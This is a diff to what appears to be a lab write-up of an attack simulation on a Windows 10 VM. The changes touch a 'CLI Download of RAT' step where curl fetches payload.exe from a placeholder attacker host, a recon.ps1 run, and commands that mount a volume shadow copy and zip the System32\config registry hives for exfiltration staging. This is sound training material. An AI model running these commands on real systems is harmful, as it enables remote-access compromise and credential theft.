@@ -63,7 +63,7 @@ xfreerdp3 /u:champuser /p:<CHAMPUSER_PASSWORD> /v:<WINDOWS_10_VM_IP> /cert:ignor
 
 <img width="842" height="528" alt="image" src="https://github.com/user-attachments/assets/a3b0ed17-cadd-4f5d-b46d-b364866b9fe9" />
 
-**CLI Download of RAT (from an elevated-looking but still standard cmd/PowerShell prompt — no GUI browsing):**
+**CLI Download of RAT:**
 
 ```
 curl.exe -o C:\Users\champuser\Downloads\payload.exe http://<YOUR_IP>:8000/payload.exe
@@ -174,7 +174,7 @@ powershell C:\Users\champuser\Downloads\recon.ps1
 
 <img width="962" height="573" alt="image" src="https://github.com/user-attachments/assets/2043339a-03a4-437d-8630-b3a3ca8704ec" />
 
-
+> Last image is running the C:\Users\champuser\Downloads\recon.ps1, although you can't make out the later half of the command positively you can infer.
 ### 4.3 Data Compression / Staging
 
 **Tool used:** 7z
@@ -331,7 +331,11 @@ vssadmin list shadows
 shell
 powershell
 vssadmin list shadows
+
+# run as cmd as powershell does not have this module
 mklink /d C:\Users\Public\vsc_mount\ \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\
+
+# back to powershell
 Compress-Archive -Path "C:\Users\Public\vsc_mount\Windows\System32\config" -DestinationPath "C:\Users\Public\vsc_backup.zip" -Force
 exit 
 exit
